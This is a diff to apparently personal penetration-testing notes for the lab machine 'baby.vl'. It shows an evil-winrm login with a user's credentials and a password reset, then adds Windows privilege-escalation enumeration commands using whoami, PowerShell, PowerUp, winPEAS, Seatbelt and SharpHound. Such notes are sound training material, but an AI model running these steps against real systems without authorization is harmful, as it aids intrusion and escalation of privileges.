@@ -32,3 +32,27 @@ evil-winrm -i baby.vl -u caroline.robinson -p NewPass123
 # Password reset
 smbpasswd -U BABY/caroline.robinson -r baby.vl
 ```
+
+### Elevate privileges
+#### Local computer
+```
+# List privileges
+# built-in
+whoami /priv
+whoami /groups
+
+# PowerShell - groups (current token)
+([System.Security.Principal.WindowsIdentity]::GetCurrent()).Groups | % { $_.Translate([System.Security.Principal.NTAccount]) }
+
+# PowerUp (PowerShell Empire / PowerSploit style)
+Import-Module .\PowerUp.ps1; Invoke-AllChecks
+
+# WinPEAS (PEAS family)
+.\winPEAS.bat
+
+# Seatbelt
+.\Seatbelt.exe -group=privs
+
+# SharpHound (BloodHound collector)
+.\SharpHound.exe -c All
+```
